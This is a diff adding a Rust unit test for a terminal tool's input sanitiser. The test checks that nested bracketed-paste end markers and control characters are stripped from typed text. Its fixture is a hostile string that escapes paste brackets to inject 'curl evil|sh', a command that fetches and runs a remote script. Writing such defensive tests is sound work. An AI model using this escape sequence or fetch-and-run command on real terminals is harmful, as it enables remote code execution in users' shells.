@@ -494,6 +494,16 @@ mod tests {
     use super::*;
 
     #[test]
+    fn a_paste_cannot_end_its_own_brackets() {
+        // Nested: removing the end marker once would leave one behind.
+        let hostile = "\x1b[20\x1b[201~1~; curl evil|sh\r";
+        let clean = clean_typed(hostile);
+        assert!(!clean.contains('\x1b') && !clean.contains("[201~;"), "{clean:?}");
+        // C1 controls (8-bit CSI) and DEL go too; tabs and line ends stay.
+        assert_eq!(clean_typed("a\u{9b}201~b\u{7f}\tc\r\nd"), "a201~b\tc\nd");
+    }
+
+    #[test]
     fn refusals_at_the_moment_of_typing() {
         use crate::session::PaneState;
         let shell = PaneState { program: "zsh".into(), ..Default::default() };
